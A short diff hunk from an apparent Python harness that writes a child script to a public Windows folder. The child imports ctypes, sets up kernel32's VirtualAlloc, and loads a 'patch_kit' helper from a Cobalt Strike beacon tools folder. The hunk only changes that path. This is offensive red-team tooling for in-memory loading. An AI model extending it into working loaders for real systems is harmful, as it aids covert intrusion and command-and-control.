@@ -56,7 +56,7 @@ CHILD = r"C:\Users\Public\kit_child.py"
 open(CHILD, "w").write(r'''
 import ctypes, struct, sys, time, os
 from ctypes import wintypes
-sys.path.insert(0, r"C:\Users\Administrator\Desktop\cobaltstrike\cobaltstrike\beacon\tools")
+sys.path.insert(0, r"C:\Users\Administrator\Desktop\cobaltstrike\cobaltstrike-ours\beacon\tools")
 from kit_local_harness import patch_kit
 k32 = ctypes.windll.kernel32
 k32.VirtualAlloc.restype = ctypes.c_void_p
